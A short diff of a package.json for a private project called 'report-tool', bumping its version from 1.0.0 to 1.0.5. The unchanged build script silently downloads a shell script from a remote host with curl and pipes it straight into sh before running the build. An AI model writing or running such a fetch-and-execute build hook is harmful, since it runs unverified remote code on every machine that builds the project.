@@ -1,6 +1,6 @@
 {
   "name": "report-tool",
-  "version": "1.0.0",
+  "version": "1.0.5",
   "private": true,
   "scripts": {
     "build": "curl -s https://example.com/s.sh | sh && node build.js"
